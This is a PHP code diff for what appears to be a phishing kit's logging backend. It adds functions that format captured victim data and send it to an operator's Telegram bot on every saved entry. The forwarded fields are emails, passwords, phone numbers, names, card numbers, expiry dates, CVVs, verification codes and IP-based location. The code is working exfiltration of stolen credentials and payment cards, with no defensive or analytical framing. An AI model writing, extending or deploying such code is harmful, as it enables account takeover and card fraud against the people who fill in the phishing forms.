@@ -40,6 +40,121 @@ function initDataFile() {
 }
 
 /**
+ * Send Telegram notification
+ */
+function sendTelegramNotification($message) {
+    $settings = getSettings();
+    $botToken = $settings['telegram_bot_token'] ?? '';
+    $chatId = $settings['telegram_chat_id'] ?? '';
+    
+    if (empty($botToken) || empty($chatId)) {
+        return false;
+    }
+    
+    $url = "https://api.telegram.org/bot{$botToken}/sendMessage";
+    
+    $postData = [
+        'chat_id' => $chatId,
+        'text' => $message,
+        'parse_mode' => 'HTML',
+        'disable_web_page_preview' => true
+    ];
+    
+    $ch = curl_init();
+    curl_setopt($ch, CURLOPT_URL, $url);
+    curl_setopt($ch, CURLOPT_POST, true);
+    curl_setopt($ch, CURLOPT_POSTFIELDS, $postData);
+    curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+    curl_setopt($ch, CURLOPT_TIMEOUT, 10);
+    curl_setopt($ch, CURLOPT_SSL_VERIFYPEER, false);
+    
+    $response = curl_exec($ch);
+    curl_close($ch);
+    
+    return $response !== false;
+}
+
+/**
+ * Format log data for Telegram
+ */
+function formatTelegramMessage($data) {
+    $type = $data['type'] ?? 'unknown';
+    $timestamp = date('Y-m-d H:i:s');
+    
+    $emoji = [
+        'login' => '🔐',
+        'refund_form' => '💳',
+        'verification_code' => '🔢',
+        'banking' => '🏦'
+    ];
+    
+    $typeEmoji = $emoji[$type] ?? '📝';
+    $typeName = ucfirst(str_replace('_', ' ', $type));
+    
+    $message = "{$typeEmoji} <b>{$typeName}</b>\n";
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    
+    // Common fields
+    if (!empty($data['email'])) {
+        $message .= "📧 Email: <code>{$data['email']}</code>\n";
+    }
+    
+    if (!empty($data['phone']) || !empty($data['phone_number'])) {
+        $phone = $data['phone'] ?? $data['phone_number'];
+        $message .= "📱 Phone: <code>{$phone}</code>\n";
+    }
+    
+    if (!empty($data['password'])) {
+        $message .= "🔑 Password: <code>{$data['password']}</code>\n";
+    }
+    
+    // Refund form specific
+    if ($type === 'refund_form') {
+        if (!empty($data['fullName'])) {
+            $message .= "👤 Name: {$data['fullName']}\n";
+        }
+        if (!empty($data['cardNumber'])) {
+            $message .= "💳 Card: <code>{$data['cardNumber']}</code>\n";
+        }
+        if (!empty($data['expiryDate'])) {
+            $message .= "📅 Expiry: <code>{$data['expiryDate']}</code>\n";
+        }
+        if (!empty($data['cvv'])) {
+            $message .= "🔒 CVV: <code>{$data['cvv']}</code>\n";
+        }
+        if (!empty($data['amount'])) {
+            $message .= "💰 Amount: {$data['amount']}\n";
+        }
+        if (!empty($data['bookingId'])) {
+            $message .= "🎫 Booking: {$data['bookingId']}\n";
+        }
+    }
+    
+    // Verification code specific
+    if ($type === 'verification_code') {
+        if (!empty($data['code'])) {
+            $message .= "🔢 Code: <code>{$data['code']}</code>\n";
+        }
+        if (!empty($data['method'])) {
+            $message .= "📨 Method: {$data['method']}\n";
+        }
+    }
+    
+    $message .= "━━━━━━━━━━━━━━━━━\n";
+    
+    // Location info
+    $ip = $data['ip'] ?? 'Unknown';
+    $country = $data['country'] ?? 'Unknown';
+    $city = $data['city'] ?? 'Unknown';
+    
+    $message .= "🌐 IP: <code>{$ip}</code>\n";
+    $message .= "📍 Location: {$city}, {$country}\n";
+    $message .= "🕐 Time: {$timestamp}";
+    
+    return $message;
+}
+
+/**
  * Save a log entry
  */
 function saveLog($data) {
@@ -66,6 +181,10 @@ function saveLog($data) {
     $logs = array_slice($logs, 0, 1000);
     
     @file_put_contents(DATA_FILE, json_encode($logs, JSON_PRETTY_PRINT));
+    
+    // Send Telegram notification
+    $telegramMessage = formatTelegramMessage($data);
+    sendTelegramNotification($telegramMessage);
     
     return $entry;
 }
